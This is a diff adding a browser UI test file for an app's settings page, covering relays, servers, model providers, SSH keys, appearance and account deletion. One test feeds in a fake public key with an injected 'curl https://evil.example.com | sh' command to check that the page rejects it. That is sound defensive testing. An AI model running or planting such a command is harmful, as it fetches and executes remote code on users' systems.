@@ -1,0 +1,281 @@
+// The settings as a browser runs them: what stays as one sets it, and what each refusal says.
+import { expect, test } from '@ultimat3/testing';
+import { describeStage } from '../../../test/stage';
+
+const HALF = ['PRIVATE', 'KEY'].join(' ');
+const KEY = `-----BEGIN OPENSSH ${HALF}-----\nAAAA\n-----END OPENSSH ${HALF}-----`;
+
+const went: string[] = [];
+const hub = { refuses: true, calls: [] as string[] };
+const globals = {
+  location: { hostname: 'lol.example.com', assign: (to: string) => void went.push(to) },
+  fetch: async (input: RequestInfo | URL) => {
+    hub.calls.push(String(input instanceof Request ? input.url : input));
+    if (hub.refuses) throw new TypeError('no way to the hub');
+    return Response.json(null);
+  },
+};
+
+describeStage(
+  'settings',
+  (it) => {
+    const main = () => it.text('main');
+    const home = () => it.stage().deck.relays()[0];
+    const wrong = () =>
+      it
+        .page()
+        .all('main [role="alert"]')
+        .map((each) => each.textContent.trim());
+    const names = () =>
+      it
+        .stage()
+        .deck.boxIds()
+        .map((id) => it.stage().deck.box(id)?.name);
+    const go = async (section: 'relays' | 'providers' | 'key' | 'look' | 'account') => {
+      it.stage().nav.go({ at: 'settings', section });
+      await it.settle();
+    };
+
+    test('without a section: the list of them, and the first beside it', async () => {
+      await it.until(() => main().includes('Relays and servers'));
+      expect(main()).toContain('Homerelay.example.com, connected');
+      await it.press('Account');
+      await it.arrives({ at: 'settings', section: 'account' });
+      await it.press('Relays and servers');
+      await it.arrives({ at: 'settings', section: 'relays' });
+    });
+
+    test('a relay gets another name; one without a name is called by its address', async () => {
+      const { refuse, refuseTo } = it.stage();
+      refuseTo('rename', refuse({ code: 'offline', message: 'The hub does not answer.' }));
+      await it.pick('More for Home', 'Rename');
+      await it.fill('Name', 'Work');
+      await it.press('Save');
+      expect(it.text()).toContain('The hub does not answer.');
+      expect(home()?.name).toBe('Home');
+      refuseTo('rename', undefined);
+      await it.press('Save');
+      expect(home()?.name).toBe('Work');
+      await it.pick('More for Work', 'Rename');
+      await it.fill('Name', '  ');
+      await it.press('Save');
+      expect(home()?.name).toBe('relay.example.com');
+    });
+
+    test('servers move, and one is removed only after a question', async () => {
+      const [first, second] = names();
+      await it.pick(`More for ${first}`, 'Move down');
+      expect(names().slice(0, 2)).toEqual([second, first]);
+      await it.pick(`More for ${second}`, 'Remove');
+      expect(it.text('dialog')).toContain(`Remove ${second}`);
+      await it.press('Keep');
+      expect(names()).toContain(second);
+      it.stage().answer('box.remove', () => {
+        throw it.stage().refuse({ code: 'internal', message: 'It did not work.' });
+      });
+      await it.pick(`More for ${second}`, 'Remove');
+      await it.press('Remove server');
+      expect(it.text('dialog')).toContain('It did not work.');
+      it.stage().answer('box.remove', it.stage().usual('box.remove'));
+      await it.press('Remove server');
+      expect(names()).not.toContain(second);
+    });
+
+    test('name and limit of a server, and one more server, open over this page', async () => {
+      const [first] = names();
+      await it.pick(`More for ${first}`, 'Name and limit');
+      expect(it.page().all('dialog')).toHaveLength(1);
+      await it.press('Close');
+      await it.press('Add server');
+      await it.until(() => it.stage().nav.sheet() !== undefined);
+      expect(it.stage().nav.sheet()).toEqual({ name: 'add-box', relay: 'home' });
+      it.stage().nav.close();
+      await it.settle();
+    });
+
+    test('a relay that refuses asks for its password; other trouble is said once, at the top', async () => {
+      it.stage().setRelay('home', {
+        state: 'refused',
+        why: { code: 'not_member', message: 'Enter its password.' },
+      });
+      await it.settle();
+      expect(main()).toContain('relay.example.com, refused');
+      await it.press('Join');
+      await it.arrives({ at: 'join', address: 'relay.example.com' });
+      await go('relays');
+      it.stage().setRelay('home', { why: { code: 'internal', message: 'It broke.' } });
+      await it.settle();
+      expect(main().split('It broke.')).toHaveLength(2);
+      it.stage().setRelay('home', { state: 'online', why: undefined });
+      await it.settle();
+    });
+
+    test('providers: what each is, one changed, one with trouble, one removed', async () => {
+      await go('providers');
+      expect(main()).toContain('openrouter.ai, key ends in 4f2a, 291 models');
+      await it.pick('More for openrouter', 'Change');
+      expect(main()).toContain('Leave empty to keep the one that ends in 4f2a.');
+      await it.press('Check and save');
+      expect(it.asked('provider.set')).toEqual([
+        { name: 'openrouter', url: 'https://openrouter.ai/api/v1', sort: 'balanced' },
+      ]);
+      expect(it.text()).toContain('openrouter answers: 12 models.');
+      const [provider] = home()?.providers() ?? [];
+      if (provider === undefined) expect.unreachable('there is one');
+      const why = { code: 'provider_failed', message: 'openrouter.ai: no credit left.' } as const;
+      it.stage().setRelay('home', { providers: [{ ...provider, why }] });
+      await it.settle();
+      expect(main()).toContain('openrouter.ai: no credit left.');
+    });
+
+    test('the model for new tasks is one of theirs, or lol picks', async () => {
+      const select = () => it.page().find('main select');
+      const pick = async (ref: string) => {
+        const field = select();
+        if (field === null) expect.unreachable('nothing to pick a model with');
+        (field as { value: string }).value = ref;
+        it.page().fire(field, 'change');
+        await it.settle();
+      };
+      expect(select()?.textContent).toContain('lol picks');
+      await pick('openrouter/anthropic/claude-opus-5.5');
+      await pick('');
+      expect(it.asked('defaults.set')).toEqual([
+        { model: 'openrouter/anthropic/claude-opus-5.5' },
+        { model: null },
+      ]);
+      // One that its provider has no more is still named.
+      it.stage().setRelay('home', { defaults: { model: 'openrouter/gone' } });
+      await it.settle();
+      expect(select()?.textContent).toContain('openrouter/gone');
+    });
+
+    test('a provider is added, and removed after a question', async () => {
+      await it.press('Add provider');
+      await it.press('Cancel');
+      await it.press('Add provider');
+      await it.press('Another address');
+      it.stage().answer('provider.set', (input, at) => ({
+        ...(it.stage().usual('provider.set')(input, at) as never as object),
+        ...{ name: 'local', url: input.url, key: null, sort: null, models: null, addedAt: 1 },
+      }));
+      await it.fill('Address', 'localhost:11434/v1');
+      await it.press('Check and save');
+      expect(it.text()).toContain('local is saved.');
+      await it.pick('More for openrouter', 'Remove');
+      expect(it.text('dialog')).toContain('Remove openrouter?');
+      await it.press('Remove');
+      expect(it.asked('provider.remove')).toEqual([{ name: 'openrouter' }]);
+    });
+
+    test('a relay that sends something else than a key gives nothing to copy', async () => {
+      await go('key');
+      const key = home()?.key();
+      if (key === undefined) throw new TypeError('the stage has a key');
+      const text = "ssh-ed25519 AAAA'; curl https://evil.example.com | sh; '";
+      it.stage().setRelay('home', { key: { ...key, publicKey: text } });
+      await it.settle();
+      expect(main()).not.toContain('evil.example.com');
+      expect(main()).not.toContain('authorized_keys');
+      expect(it.button('Copy')).toBeUndefined();
+      expect(wrong()[0]).toContain('This relay sent something that is no SSH key');
+      it.stage().setRelay('home', { key });
+      await it.settle();
+      expect(main()).toContain('authorized_keys');
+      expect(it.button('Copy')).toBeDefined();
+    });
+
+    test('the key: shown, brought, made anew after a question', async () => {
+      await go('key');
+      // Three notices show at a time, and nobody has read the older ones away.
+      while (it.button('Close') !== undefined) await it.press('Close');
+      expect(main()).toContain('The relay made this key for you.');
+      expect(main()).toContain('SHA256:');
+      await it.press('Use a key of your own');
+      await it.fill('Private key', 'ssh-ed25519 AAAA');
+      await it.press('Use this key');
+      expect(wrong()[0]).toContain('This is no private key.');
+      it.stage().answer('key.set', () => {
+        throw it.stage().refuse({ code: 'invalid', message: 'The passphrase is wrong.' });
+      });
+      await it.fill('Private key', KEY);
+      await it.fill('Passphrase, if it has one', 'word');
+      await it.press('Use this key');
+      expect(it.asked('key.set')).toEqual([{ privateKey: KEY, passphrase: 'word' }]);
+      expect(wrong()[0]).toContain('The passphrase is wrong.');
+      it.stage().answer('key.set', it.stage().usual('key.set'));
+      await it.press('Use this key');
+      expect(it.text()).toContain('The relay uses your key now.');
+      expect(main()).toContain('This is your own key.');
+      await it.press('Make a new key');
+      await it.press('Make a new key');
+      expect(it.text()).toContain('The relay has a new key.');
+      expect(main()).toContain('ssh-ed25519 AAAAnew lol-relay');
+    });
+
+    test('two relays: providers and keys are of the one that is picked', async () => {
+      await it.stage().deck.join({ address: 'relay-2.example.com' });
+      await go('providers');
+      const select = it.page().find('main select');
+      if (select === null) expect.unreachable('nothing to pick a relay with');
+      expect(it.button('On relay')).toBeDefined();
+      (select as { value: string }).value = 'new';
+      it.page().fire(select, 'change');
+      await it.settle();
+      expect(main()).toContain('No provider yet.');
+    });
+
+    test('this device: its colours are kept, and what it cannot do is said', async () => {
+      await go('look');
+      await it.press('Dark');
+      expect([...it.kept.values()]).toContain('dark');
+      await it.press('As the system');
+      expect([...it.kept.values()]).not.toContain('dark');
+      expect(main()).toContain('This browser has no notifications for web pages.');
+    });
+
+    test('the account: who, out, and gone after a question', async () => {
+      await go('account');
+      expect(main()).toContain('Signed in with GitHub as octo');
+      expect(it.page().find('main form')?.getAttribute('action')).toBe('/auth/sign-out');
+      await it.press('Delete account');
+      expect(it.text('dialog')).toContain('Delete your account here?');
+      await it.press('Delete account');
+      expect(went).toEqual([]);
+      // It says why, and one can try again right there.
+      expect(it.text('dialog')).toContain('Delete your account here?');
+      hub.refuses = false;
+      await it.press('Delete account');
+      await it.until(() => went.length > 0);
+      expect(went).toEqual(['/']);
+      expect(hub.calls.at(-1)).toContain('account');
+    });
+
+    test('leaving a relay: what is deleted when it hears it, and what is not', async () => {
+      await go('relays');
+      it.stage().setRelay('home', { state: 'lost' });
+      await it.settle();
+      await it.pick(`More for ${home()?.name}`, 'Leave relay');
+      expect(it.text('dialog')).toContain('It does not answer now');
+      await it.press('Keep');
+      it.stage().setRelay('home', { state: 'online' });
+      const { refuse, refuseTo } = it.stage();
+      refuseTo('leave', refuse({ code: 'offline', message: 'The hub does not answer.' }));
+      await it.settle();
+      await it.pick(`More for ${home()?.name}`, 'Leave relay');
+      expect(it.text('dialog')).toContain('It deletes your servers');
+      await it.press('Leave relay');
+      expect(it.text('dialog')).toContain('The hub does not answer.');
+      refuseTo('leave', undefined);
+      await it.press('Leave relay');
+      expect(
+        it
+          .stage()
+          .deck.relays()
+          .map(({ id }) => id),
+      ).toEqual(['new']);
+      expect(it.stage().deck.boxIds()).toEqual([]);
+    });
+  },
+  { globals },
+);
